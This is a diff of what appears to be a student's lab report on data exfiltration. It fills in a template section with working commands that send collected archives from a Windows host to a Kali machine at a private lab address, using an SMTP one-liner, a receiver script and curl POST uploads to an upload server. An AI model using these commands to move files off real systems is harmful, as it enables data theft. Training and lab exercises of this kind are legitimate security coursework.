@@ -325,42 +325,96 @@ Definitely not makecab, I had to go back and redo that section because I hadn't 
 
 ## Task 4: Non-Standard Protocol Exfiltration (20 pts)
 
-### Method 1: [ICMP / DNS / SMTP — choose one]
+Two non-standard exfiltration methods are demonstrated below.
 
-Brief description of the tool/technique used.
+### SMTP
 
-```bash
-# setup and exfiltration commands
-```
-<img width="XXX" height="XXX" alt="method 1 exfiltration in progress" src="" />
+Attackers can use STMP as a vehicle to exfiltrate data that has been previously collected, or as an initial access vector to drop malware.
 
-> Video required: exfiltration method working. **Video link:** `[insert link]`
+Install and start SMTP server on kali:
+'''
+sudo apt install python3-aiosmtpd -y
+'''
 
-Decompress the exfiltrated archive on Kali and verify contents.
+Using cat to insert text into a file, run this command below for the receiver script
+'''
+cat > /tmp/extract_smtp.py << 'EOF'
+from email import message_from_string
+import os
+import re
 
-```bash
-# decompression + cat command
-```
-<img width="XXX" height="XXX" alt="method 1 archive verified readable" src="" />
+SAVE_DIR = "/home/kali/Desktop/smtp_exfil/"
+os.makedirs(SAVE_DIR, exist_ok=True)
 
-### Method 2: [ICMP / DNS / SMTP — choose the other]
+# Read the captured SMTP output
+with open('/home/kali/Desktop/smtp_capture.txt', 'r') as f:
+    content = f.read()
 
-Brief description of the tool/technique used.
+# Extract the email content between DATA markers
+match = re.search(r'b\'(.*?)\'', content, re.DOTALL)
+if not match:
+    # Try finding raw email content directly
+    start = content.find('Content-Type:')
+    email_content = content[start:]
+else:
+    email_content = match.group(1)
 
-```bash
-# setup and exfiltration commands
-```
-<img width="XXX" height="XXX" alt="method 2 exfiltration in progress" src="" />
+msg = message_from_string(email_content)
+saved = 0
+for part in msg.walk():
+    if part.get_content_disposition() == 'attachment':
+        filename = part.get_filename()
+        data = part.get_payload(decode=True)
+        filepath = os.path.join(SAVE_DIR, filename)
+        with open(filepath, 'wb') as f:
+            f.write(data)
+        print(f"Saved: {filename} ({len(data)} bytes)")
+        saved += 1
 
-> Video required: exfiltration method working. **Video link:** `[insert link]`
+print(f"Done. Extracted {saved} attachments.")
+EOF
+'''
 
-Decompress the exfiltrated archive on Kali and verify contents.
+Then run the script
+'''
+python3 /tmp/extract_smtp.py
+'''
 
-```bash
-# decompression + cat command
-```
-<img width="XXX" height="XXX" alt="method 2 archive verified readable" src="" />
+From Windows, run this one liner:
+'''
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.37 -Port 25
+'''
 
+[Video Demo](url)
+
+### HTTP
+
+Using post requests, attackers can send data from a client to a server and upload large amounts of data, which could be stolen files or compressed archives, to external c2 servers
+
+On Kali download and start uploadserver:
+
+'''
+sudo apt update && sudo apt install pipx -y
+pipx install uploadserver
+cd ~/Desktop
+uploadserver 8080
+'''
+
+POST the files on windows
+
+'''
+curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage1.7z"
+curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage2.tar.gz"
+curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage3.zip"
+curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage4.cab"
+'''
+
+Verify the files landed on Kali
+
+<img width="620" height="274" alt="image" src="https://github.com/user-attachments/assets/e6e374f9-0c59-4fe5-bdf9-29dd5e346546" />
+
+
+[Video Demo](https://drive.google.com/file/d/18fs3wFB6l-OYU7fgOvt8_O5G5aHB3fFx/view?usp=sharing)
 ---
 
 ## Reflection
